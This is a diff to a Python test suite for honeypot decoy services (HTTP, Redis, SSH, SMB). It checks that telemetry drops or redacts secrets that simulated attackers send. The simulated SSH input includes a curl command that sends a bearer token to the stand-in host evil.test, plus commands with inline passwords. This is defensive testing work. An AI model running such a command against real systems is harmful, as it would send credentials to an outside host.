@@ -205,7 +205,8 @@ def test_smb_decoy_extracts_share_probe_and_emits_event(
     assert parsed.event_type == "smb_probe"
     assert "Billing" in parsed.details["shares"]
     assert "IPC$" in parsed.details["shares"]
-    assert any("10.10.10.1\\Billing" in s for s in parsed.details["extracted_strings"])
+    assert "extracted_strings" not in parsed.details
+    assert parsed.details["protocol"] == "SMB1"
 
 
 def test_emit_event_logs_warning_when_backend_unreachable(
@@ -362,9 +363,8 @@ def test_recursive_telemetry_sanitization_and_http_secret_redaction(
     ):
         assert leaked not in serialized_nested
 
-    assert nested_payload["query_params"]["token"] == "[REDACTED]"
-    assert nested_payload["query_params"]["api_key"] == "[REDACTED]"
-    assert nested_payload["query_params"]["page"] == "1"
+    assert nested_payload["query_param_keys"] == ["token", "api_key", "page"]
+    assert "query_params" not in nested_payload
     assert nested_payload["credentials"]["nested"]["access_token"] == "[REDACTED]"
     assert nested_payload["credentials"]["nested"]["client_secret"] == "[REDACTED]"
     assert nested_payload["credentials"]["nested"]["note"].endswith("...[TRUNCATED]")
@@ -373,5 +373,130 @@ def test_recursive_telemetry_sanitization_and_http_secret_redaction(
 
     raw_payload = captured_backend_posts[1][1]["details"]
     assert "raw-unparsed-super-secret-body" not in str(raw_payload)
-    assert raw_payload["credentials"]["raw_body_redacted"] is True
-    assert raw_payload["credentials"]["body_length"] == len(b"raw-unparsed-super-secret-body")
+    assert "credentials" not in raw_payload
+    assert raw_payload["body_meta"]["content_type"] == "text/plain"
+    assert raw_payload["body_meta"]["body_length"] == len(b"raw-unparsed-super-secret-body")
+
+
+def test_decoy_redaction_edge_cases_across_all_four_services(
+    captured_backend_posts: list[tuple[str, dict[str, Any]]],
+) -> None:
+    secret = "SYNTH_SUPER_SECRET_99182"
+
+    # 1. HTTP: raw text/plain, malformed JSON, query param values (even non-secret key)
+    http_app = create_http_decoy_app(bind_host="10.10.10.1", bind_port=8088)
+
+    async def _run_http() -> None:
+        transport = httpx.ASGITransport(app=http_app, client=("10.10.10.10", 51200))
+        async with httpx.AsyncClient(
+            transport=transport, base_url="http://10.10.10.1:8088"
+        ) as client:
+            await client.post(
+                f"/login?note={secret}&tab=main",
+                content=f"body={secret}".encode("utf-8"),
+                headers={"Content-Type": "text/plain"},
+            )
+            await client.post(
+                "/admin",
+                content=f'{{"broken": "{secret}'.encode("utf-8"),
+                headers={"Content-Type": "application/json"},
+            )
+
+    asyncio.run(_run_http())
+
+    # 2. Redis: HELLO ... AUTH <pw> and SET token <value>
+    async def _run_redis() -> None:
+        server = await start_redis_decoy(host="127.0.0.1", port=0)
+        port = server.sockets[0].getsockname()[1]
+        try:
+            reader, writer = await asyncio.open_connection("127.0.0.1", port)
+            writer.write(f"HELLO 3 AUTH default {secret}\r\n".encode("utf-8"))
+            await writer.drain()
+            await asyncio.wait_for(reader.read(512), timeout=2.0)
+            writer.write(f"SET token {secret}\r\n".encode("utf-8"))
+            await writer.drain()
+            await asyncio.wait_for(reader.read(512), timeout=2.0)
+            writer.close()
+            await writer.wait_closed()
+        finally:
+            server.close()
+            await server.wait_closed()
+
+    asyncio.run(_run_redis())
+
+    # 3. SSH: inline credentials in commands
+    async def _run_ssh() -> None:
+        server = await start_ssh_decoy(host="127.0.0.1", port=0)
+        port = server.sockets[0].getsockname()[1]
+        try:
+            async with asyncssh.connect(
+                "127.0.0.1",
+                port=port,
+                username="root",
+                password=secret,
+                known_hosts=None,
+            ) as conn:
+                for cmd in (
+                    f"mysql -u root -p{secret}",
+                    f"app --password={secret}",
+                    f"curl -H 'Authorization: Bearer {secret}' http://evil.test/",
+                    f"export token={secret}",
+                ):
+                    await conn.run(cmd, check=False)
+            await asyncio.sleep(0.05)
+        finally:
+            server.close()
+            await server.wait_closed()
+
+    asyncio.run(_run_ssh())
+
+    # 4. SMB: raw bytes with arbitrary payload string + known share
+    async def _run_smb() -> None:
+        server = await start_smb_decoy(host="127.0.0.1", port=0)
+        port = server.sockets[0].getsockname()[1]
+        try:
+            reader, writer = await asyncio.open_connection("127.0.0.1", port)
+            writer.write(
+                f"\x00\x00\x00\x45\xffSMB\\\\10.10.10.1\\Billing\x00{secret}\x00".encode("latin1")
+            )
+            await writer.drain()
+            writer.write_eof()
+            await reader.read()
+            writer.close()
+            await writer.wait_closed()
+        finally:
+            server.close()
+            await server.wait_closed()
+
+    asyncio.run(_run_smb())
+
+    assert len(captured_backend_posts) >= 8
+    for _url, payload in captured_backend_posts:
+        assert secret not in str(payload), f"Secret leaked in event: {payload}"
+
+    # Verify HTTP raw/malformed bodies only store content_type + body_length (no raw body)
+    http_text_details = captured_backend_posts[0][1]["details"]
+    assert "raw_body" not in str(http_text_details)
+    assert http_text_details["body_meta"]["content_type"] == "text/plain"
+    assert http_text_details["body_meta"]["body_length"] > 0
+    assert http_text_details["query_param_keys"] == ["note", "tab"]
+
+    http_bad_json_details = captured_backend_posts[1][1]["details"]
+    assert http_bad_json_details["body_meta"]["content_type"] == "application/json"
+
+    # Verify Redis stores only command name and arg count
+    redis_hello = captured_backend_posts[2][1]["details"]
+    assert redis_hello["command"] == "HELLO"
+    assert redis_hello["arg_count"] == 4
+    assert "args" not in redis_hello
+
+    redis_set = captured_backend_posts[3][1]["details"]
+    assert redis_set["command"] == "SET"
+    assert redis_set["arg_count"] == 2
+    assert "args" not in redis_set
+
+    # Verify SMB omits arbitrary extracted_strings
+    smb_details = captured_backend_posts[-1][1]["details"]
+    assert "extracted_strings" not in smb_details
+    assert "Billing" in smb_details["shares"]
+    assert smb_details["bytes_received"] > 0
